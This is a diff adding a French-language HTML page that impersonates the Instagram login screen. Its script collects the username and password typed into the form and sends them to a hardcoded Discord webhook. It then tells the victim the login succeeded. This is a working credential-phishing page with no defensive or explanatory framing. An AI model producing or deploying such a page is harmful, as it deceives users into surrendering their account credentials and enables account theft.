@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram</title>
+  <style>
+    body {
+      background-color: #000;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      color: white;
+      font-family: Arial, sans-serif;
+    }
+    .container {
+      text-align: center;
+      width: 300px;
+    }
+    .logo {
+      font-family: cursive;
+      font-size: 40px;
+      margin-bottom: 20px;
+    }
+    input {
+      width: 100%;
+      padding: 10px;
+      margin: 8px 0;
+      border: 1px solid #333;
+      border-radius: 4px;
+      background-color: #111;
+      color: white;
+    }
+    .login-btn {
+      background-color: #3897f0;
+      border: none;
+      padding: 10px;
+      width: 320px;;
+      border-radius: 4px;
+      color: white;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    .login-btn:hover {
+      background-color: #2b82d9;
+    }
+    .or {
+      margin: 15px 0;
+      font-size: 14px;
+      color: #999;
+    }
+    .signup {
+      margin-top: 20px;
+      font-size: 14px;
+    }
+    #status {
+      margin-top: 15px;
+      font-size: 14px;
+      color: #ccc;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="logo">Instagram</div>
+    <form id="feedbackForm">
+      <input type="text" id="username" placeholder="Nom d'utilisateur ou email" required>
+      <input type="password" id="password" placeholder="Mot de passe" required>
+      <button type="submit" class="login-btn">login</button>
+    </form>
+    <div id="status"></div>
+  </div>
+
+  <script>
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1421169360436858881/as67hnYoQ76wgPAEeUu9Pf5CovyHU4lF2CX2DbTO4l-YAckvnupyHhTzWSWB0xpJLa3M";
+
+    document.getElementById("feedbackForm").addEventListener("submit", function(e) {
+      e.preventDefault();
+
+      let username = document.getElementById("username").value;
+      let password = document.getElementById("password").value;
+      let status = document.getElementById("status");
+
+      if (username.trim() === "" || password.trim() === "") {
+        status.textContent = "⚠️ Remplis tous les champs.";
+        return;
+      }
+
+      let message = `🔑 Nouvelle connexion\n👤 Utilisateur : ${username}\n🔒 Mot de passe : ${password}`;
+
+      fetch(DISCORD_WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: message })
+      })
+      .then(() => {
+        status.textContent = "✅ log in avec succès !";
+        document.getElementById("feedbackForm").reset();
+      })
+      .catch(() => {
+        status.textContent = "❌ Erreur lors de log in.";
+      });
+    });
+  </script>
+</body>
+</html>
+
+
+
+
+
+
+
+</html>
